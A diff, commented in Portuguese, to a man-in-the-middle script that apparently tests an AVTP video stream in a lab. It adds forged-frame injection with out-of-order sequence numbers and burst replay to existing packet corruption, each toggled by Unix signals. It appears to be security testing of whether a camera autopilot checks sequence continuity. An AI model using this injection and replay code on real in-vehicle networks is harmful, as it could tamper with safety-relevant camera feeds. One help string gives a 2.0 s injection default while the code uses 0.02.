@@ -30,9 +30,22 @@ O stream nunca para por causa do liga/desliga — só muda se os quadros saem
 limpos ou adulterados.
 
 Liga/desliga:
-    --corrupt                 : começa já atacando (default: começa limpo)
-    kill -USR1 <pid>          : alterna ligado/desligado em tempo real
-                                (o PID é impresso ao subir; SIGUSR1 = toggle)
+    kill -USR1 <pid>          : alterna corrupção ligada/desligada em tempo real
+    --inject                  : começa já injetando quadros forjados
+                                (default: começa desligado)
+    kill -USR2 <pid>          : alterna injeção ligada/desligada em tempo real
+    kill -HUP  <pid>          : dispara UM replay da última rajada (I-frame)
+                                capturada (precisa de --replay-capture)
+    (o PID é impresso ao subir)
+
+Três ataques independentes, todos operando no mesmo caminho em linha:
+    corrupção : muta bytes de um pacote QUE JÁ VEIO do sender (payload TS).
+    injeção   : fabrica e manda quadros EXTRAS que o sender nunca mandou
+                (clona o último quadro legítimo visto, com sequence_num
+                fora de ordem).
+    replay    : reenvia, mais tarde, uma rajada de quadros LEGÍTIMOS já
+                encaminhados antes (mesmos sequence_num originais — a
+                duplicata clássica de um ataque de replay).
 
 Uso (precisa de root — sockets RAW):
     sudo -E PYTHONPATH=. "$CONDA_PREFIX/bin/python" avtp_network/corrupted_node.py \\
@@ -56,11 +69,11 @@ import time
 from datetime import datetime
 from pathlib import Path
 
-
+# Garante que a raiz do projeto (pasta-mãe de avtp_network/) está no
+# sys.path, independente do PYTHONPATH do shell/sudo.
 _PROJECT_ROOT = str(Path(__file__).resolve().parent.parent)
 if _PROJECT_ROOT not in sys.path:
     sys.path.insert(0, _PROJECT_ROOT)
-    
 
 from avtp_network.avtp import (
     AVTP_ETHERTYPE,
@@ -89,11 +102,6 @@ def parse_args():
                          help="Interface ligada ao SWITCH (br0), por onde os quadros "
                               "(limpos ou corrompidos) são reenviados (default: veth-cn)")
 
-    # ── Liga/desliga do ataque ────────────────────────────────────────────
-    parser.add_argument("--corrupt", action="store_true",
-                         help="Começa com a corrupção LIGADA. Sem isto, o nó sobe em "
-                              "pass-through (repassa tudo intacto) até receber SIGUSR1.")
-
     # ── Parâmetros da corrupção (iguais aos do antigo --corrupt-test) ──────
     parser.add_argument("--corrupt-mode", choices=[m.value for m in CorruptionMode], default="syncbyte",
                          help="Tipo de corrupção: syncbyte | zero | bitflip (default: syncbyte).")
@@ -103,6 +111,20 @@ def parse_args():
     parser.add_argument("--corrupt-gap-ms", type=float, default=4.0,
                          help="Gap (ms) entre pacotes que sinaliza início de nova rajada/frame "
                               "(default: 4.0).")
+
+    # ── Injeção de pacotes forjados ───────────────────────────────────────
+    parser.add_argument("--inject", action="store_true",
+                         help="Começa com a injeção de quadros forjados LIGADA. Sem isto, "
+                              "sobe desligada até receber SIGUSR2.")
+    parser.add_argument("--inject-interval-s", type=float, default=0.02,
+                         help="Intervalo (s) entre cada quadro forjado injetado "
+                              "(default: 2.0).")
+
+    # ── Replay de rajada capturada ────────────────────────────────────────
+    parser.add_argument("--replay-capture", action="store_true",
+                         help="Mantém em memória a última rajada encaminhada, "
+                              "pronta pra ser reenviada com 'kill -HUP <pid>'. Sem isto, "
+                              "SIGHUP não tem o que reenviar.")
 
     # ── Saídas opcionais de monitoramento ────────────────────────────────
     parser.add_argument("--display", action="store_true",
@@ -121,7 +143,7 @@ class CorruptedNode:
 
         # Estado do ataque (alternado por SIGUSR1). Bool é atribuído
         # atomicamente, então o handler de sinal pode trocá-lo sem lock.
-        self.corrupt_enabled = args.corrupt
+        self.corrupt_enabled = False
 
         # O harness de corrupção é sempre construído; só é CHAMADO quando
         # corrupt_enabled. Assim o liga/desliga não recria o estado de
@@ -132,6 +154,30 @@ class CorruptedNode:
             mode=CorruptionMode(args.corrupt_mode),
             enabled=True,
         )
+
+        # ── Injeção de pacotes forjados (alternada por SIGUSR2) ───────────
+        # Clona o ÚLTIMO quadro legítimo visto e manda cópias com sequence_num fora de
+        # ordem, numa thread própria, independente do que está chegando no
+        # RX — a injeção não é uma reação a tráfego recebido.
+        self.inject_enabled = args.inject
+        self.inject_interval_s = args.inject_interval_s
+        self.packets_injected = 0
+        self._last_raw_pkt: bytes | None = None
+        self._injector_thread = threading.Thread(target=self._injector_loop, daemon=True)
+        self._injector_thread.start()
+
+        # ── Captura pra replay (disparada por SIGHUP) ─────────────────────
+        # Delimita rajadas (frames) pelo mesmo gap de tempo que o
+        # CorruptionTester usa, mas de forma independente dele — assim
+        # funciona mesmo com a corrupção desligada. Guarda só a ÚLTIMA
+        # rajada completa; ao receber SIGHUP, reenvia-a com os MESMOS
+        # sequence_num originais (duplicata clássica de replay).
+        self.replay_capture_enabled = args.replay_capture
+        self.packets_replayed = 0
+        self._replay_gap_threshold = 0.004  # 4ms, igual ao default do CorruptionTester
+        self._replay_last_arrival: float | None = None
+        self._replay_current_burst: list[bytes] = []
+        self._last_completed_burst: list[bytes] = []
 
         # Estatísticas
         self.packets_received = 0
@@ -192,11 +238,78 @@ class CorruptedNode:
     # Liga/desliga via sinal
     # ------------------------------------------------------------------
 
-    def toggle(self, *_):
+    def toggle_inside_corruption(self, *_):
         self.corrupt_enabled = not self.corrupt_enabled
         estado = "LIGADA" if self.corrupt_enabled else "DESLIGADA (pass-through)"
         print(f"\n[corrupted_node] {time.strftime('%H:%M:%S')} "
               f"Corrupção agora: {estado}\n")
+
+    def toggle_inject(self, *_):
+        self.inject_enabled = not self.inject_enabled
+        estado = "LIGADA" if self.inject_enabled else "DESLIGADA"
+        print(f"\n[corrupted_node] {time.strftime('%H:%M:%S')} "
+              f"Injeção agora: {estado}\n")
+
+    # ------------------------------------------------------------------
+    # Injeção de pacotes forjados
+    # ------------------------------------------------------------------
+
+    def _injector_loop(self):
+        """Roda numa thread própria: a cada inject_interval_s, se ligado e
+        já houver um quadro legítimo pra servir de molde, injeta uma cópia
+        forjada. Independente do laço de RX — a injeção não reage a nada
+        que chegue, ela simplesmente acontece no intervalo configurado."""
+        while self.running:
+            time.sleep(self.inject_interval_s)
+            if self.inject_enabled and self._last_raw_pkt is not None:
+                self._inject_frame()
+
+    def _inject_frame(self):
+        # Clona o último quadro legítimo (mesmo Ethernet/AVTP/CIP header,
+        # mesmo MAC de origem e stream_id) e desloca o sequence_num pra
+        # fora da ordem esperada — testa se quem consome (camera_autopilot)
+        # valida continuidade de sequência ou só decodifica cegamente
+        # qualquer coisa com o stream_id certo.
+        forged = bytearray(self._last_raw_pkt)
+        forged[16] = (forged[16] + 77) & 0xFF   # sequence_num do AVTP (byte 16)
+        forged_pkt = bytes(forged)
+        self._forward(forged_pkt)
+        self.packets_injected += 1
+        
+
+    # ------------------------------------------------------------------
+    # Replay de rajada capturada
+    # ------------------------------------------------------------------
+
+    def _capture_for_replay(self, pkt: bytes):
+        now = time.time()
+        if (self._replay_last_arrival is not None
+                and (now - self._replay_last_arrival) > self._replay_gap_threshold
+                and self._replay_current_burst):
+            # Gap > limiar: a rajada anterior terminou. Vira a "última
+            # rajada completa" disponível pra replay.
+            self._last_completed_burst = self._replay_current_burst
+            self._replay_current_burst = []
+        self._replay_last_arrival = now
+        self._replay_current_burst.append(pkt)
+
+    def replay_last_burst(self, *_):
+        burst = list(self._last_completed_burst)
+        if not burst:
+            print(f"\n[corrupted_node] {time.strftime('%H:%M:%S')} "
+                  f"Replay pedido, mas ainda não há rajada completa capturada "
+                  f"(precisa de --replay-capture e de uma rajada inteira já ter passado).\n")
+            return
+        print(f"\n[corrupted_node] {time.strftime('%H:%M:%S')} "
+              f"Replay: reenviando rajada capturada ({len(burst)} pacotes, "
+              f"mesmos sequence_num originais)...\n")
+        threading.Thread(target=self._do_replay, args=(burst,), daemon=True).start()
+
+    def _do_replay(self, burst: list[bytes]):
+        for pkt in burst:
+            self._forward(pkt)
+            self.packets_replayed += 1
+            time.sleep(0.0003)  # aproxima o espaçamento intra-rajada real (sub-ms)
 
     # ------------------------------------------------------------------
     # Monitor ffplay (opcional)
@@ -280,24 +393,43 @@ class CorruptedNode:
                 ts_data = corrupted_ts
                 self.packets_corrupted += 1
 
-        self._forward(forward_pkt)
-        self._monitor(ts_data)
+        # Passa o ts_data já calculado (e já corrompido, se for o caso) pro forward 
+        self._forward(forward_pkt, ts_data)
+
+        # Molde pra injeção: sempre o último quadro realmente encaminhado
+        self._last_raw_pkt = forward_pkt
+
+        # Captura pra replay, independente do estado da corrupção.
+        if self.replay_capture_enabled:
+            self._capture_for_replay(forward_pkt)
 
         if self.packets_received % 500 == 0:
             elapsed = time.time() - self.start_time
             rate = (self.packets_forwarded / elapsed) if elapsed > 0 else 0.0
             estado = "ON" if self.corrupt_enabled else "off"
-            print(f"  [MITM {estado}] RX={self.packets_received:>6}"
+            inj_estado = "ON" if self.inject_enabled else "off"
+            print(f"  [MITM corrupt={estado} inject={inj_estado}] RX={self.packets_received:>6}"
                   f" | FWD={self.packets_forwarded:>6}"
                   f" | corrompidos={self.packets_corrupted:>5}"
+                  f" | injetados={self.packets_injected:>4}"
+                  f" | replayed={self.packets_replayed:>4}"
                   f" | perdas_RX={self.packets_lost:>4}"
                   f" | {rate:>5.0f} pkt/s")
 
-    def _forward(self, pkt: bytes):
+    def _forward(self, pkt: bytes, ts_data: bytes | None = None):
         if self.tx_sock is None:
             return
         try:
             self.tx_sock.send(pkt)
+
+            # Quem já tem o ts_data em mãos (handle_packet, que já extraiu/
+            # corrompeu antes de chamar aqui) passa ele direto — só quem não
+            # tem (injeção, replay, que só lidam com o quadro bruto) cai no
+            # parse de fallback.
+            monitor_ts = ts_data if ts_data is not None else parse_mpegts_stream_packet(pkt)
+            if monitor_ts is not None:
+                self._monitor(monitor_ts)
+
             self.packets_forwarded += 1
         except OSError as e:
             print(f"  [!] Falha ao reenviar quadro em {self.out_interface}: {e}")
@@ -324,7 +456,13 @@ class CorruptedNode:
         print(f"  TX (switch) : {self.out_interface}")
         print(f"  Corrupção   : {'LIGADA' if self.corrupt_enabled else 'desligada (pass-through)'}"
               f"  |  modo={self.tester.mode.value}")
-        print(f"  PID         : {os.getpid()}   (alterne com: sudo kill -USR1 {os.getpid()})")
+        print(f"  Injeção     : {'LIGADA' if self.inject_enabled else 'desligada'}"
+              f"  |  intervalo={self.inject_interval_s}s")
+        print(f"  Replay-cap. : {'ligada' if self.replay_capture_enabled else 'desligada'}")
+        print(f"  PID         : {os.getpid()}")
+        print(f"    sudo kill -USR1 {os.getpid()}   # liga/desliga corrupção")
+        print(f"    sudo kill -USR2 {os.getpid()}   # liga/desliga injeção")
+        print(f"    sudo kill -HUP  {os.getpid()}   # dispara 1 replay da última rajada")
         print("=" * 65)
         print("  Encaminhando quadros do sender para o switch... (Ctrl-C pra sair)\n")
 
@@ -370,6 +508,8 @@ class CorruptedNode:
         print(f"  Pacotes recebidos   : {self.packets_received}")
         print(f"  Pacotes encaminhados: {self.packets_forwarded}")
         print(f"  Pacotes corrompidos : {self.packets_corrupted}")
+        print(f"  Pacotes injetados   : {self.packets_injected}")
+        print(f"  Pacotes replayed    : {self.packets_replayed}")
         print(f"  Perdas na recepção  : {self.packets_lost}")
         print(f"  Tempo               : {elapsed:.2f} s")
         print("=" * 65)
@@ -385,7 +525,9 @@ def main():
         node.running = False
     signal.signal(signal.SIGINT, _sigint)
     signal.signal(signal.SIGTERM, _sigint)
-    signal.signal(signal.SIGUSR1, node.toggle)  # liga/desliga em tempo real
+    signal.signal(signal.SIGUSR1, node.toggle_inside_corruption)         # liga/desliga corrupção
+    signal.signal(signal.SIGUSR2, node.toggle_inject)  # liga/desliga injeção
+    signal.signal(signal.SIGHUP, node.replay_last_burst)  # dispara 1 replay
 
     node.run()
 
